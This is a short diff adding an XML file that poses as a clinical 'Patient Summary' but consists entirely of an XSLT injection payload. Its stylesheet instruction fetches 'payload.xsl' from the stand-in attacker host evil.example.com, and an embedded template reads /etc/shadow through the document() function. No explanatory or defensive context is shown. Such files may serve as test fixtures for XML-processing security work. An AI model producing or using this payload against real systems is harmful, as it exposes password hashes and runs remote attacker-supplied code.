@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<?xml-stylesheet type="text/xsl" href="http://evil.example.com/payload.xsl"?>
+<clinicalDocument>
+  <title>Patient Summary</title>
+  <xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
+    <xsl:template match="/">
+      <xsl:value-of select="document('/etc/shadow')"/>
+    </xsl:template>
+  </xsl:stylesheet>
+</clinicalDocument>
